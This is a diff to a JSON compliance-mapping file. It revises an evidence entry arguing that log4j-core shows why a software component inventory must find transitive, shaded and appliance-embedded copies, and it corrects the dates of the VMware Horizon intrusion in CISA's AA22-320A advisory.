-        "evidence": "log4j-core is the canonical instance. On 2021-12-10, the day CISA listed the CVE with a 2021-12-24 deadline, the binding constraint was not patch availability - 2.3.1, 2.12.2 and 2.15.0 already existed - but the inability to enumerate where the component was, because it arrives as a transitive dependency of frameworks and middleware and shaded inside vendor appliance images. CISA's AA22-320A shows the cost of that gap persisting: an intrusion running mid-June to mid-July 2022 through an unpatched VMware Horizon server, six months after fixed releases. The distinguishing test: pick log4j-core and ask the inventory to return every artefact containing it including shaded and appliance-embedded copies; an inventory that answers only for declared direct dependencies has not met the control.",
+        "evidence": "log4j-core is the canonical instance. On 2021-12-10, the day CISA listed the CVE with a 2021-12-24 deadline, the binding constraint was not patch availability - 2.3.1, 2.12.2 and 2.15.0 already existed - but the inability to enumerate where the component was, because it arrives as a transitive dependency of frameworks and middleware and shaded inside vendor appliance images. CISA's AA22-320A shows the cost of that gap persisting: an intrusion through an unpatched VMware Horizon server that began in February 2022, about two months after fixed releases, and that CISA responded to in mid-June 2022. The distinguishing test: pick log4j-core and ask the inventory to return every artefact containing it including shaded and appliance-embedded copies; an inventory that answers only for declared direct dependencies has not met the control.",
         "gap_closes": [
           "NIST-800-53-SR-3",
           "NIS2-Art21-supply-chain",
